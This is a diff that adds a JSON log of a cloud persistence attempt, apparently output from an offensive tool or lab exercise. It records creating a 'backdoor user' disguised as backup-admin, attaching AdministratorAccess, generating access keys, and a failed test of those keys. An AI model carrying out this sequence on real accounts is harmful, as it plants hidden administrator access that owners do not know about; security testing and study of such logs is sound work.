@@ -1,0 +1,32 @@
+{
+  "escalation_timestamp": "2026-02-11T21:07:32.610802+00:00",
+  "backdoor_user": "backup-admin",
+  "total_actions": 4,
+  "persistence_achieved": true,
+  "actions": [
+    {
+      "timestamp": "2026-02-11T21:07:25.137657+00:00",
+      "action": "CreateUser",
+      "success": true,
+      "details": "Created backdoor user: backup-admin"
+    },
+    {
+      "timestamp": "2026-02-11T21:07:27.853497+00:00",
+      "action": "AttachUserPolicy",
+      "success": true,
+      "details": "Attached AdministratorAccess to backup-admin"
+    },
+    {
+      "timestamp": "2026-02-11T21:07:30.191485+00:00",
+      "action": "CreateAccessKey",
+      "success": true,
+      "details": "Generated access keys for backup-admin"
+    },
+    {
+      "timestamp": "2026-02-11T21:07:32.608167+00:00",
+      "action": "BackdoorTest",
+      "success": false,
+      "details": "An error occurred (InvalidClientTokenId) when calling the GetCallerIdentity operation: The security token included in the request is invalid."
+    }
+  ]
+}
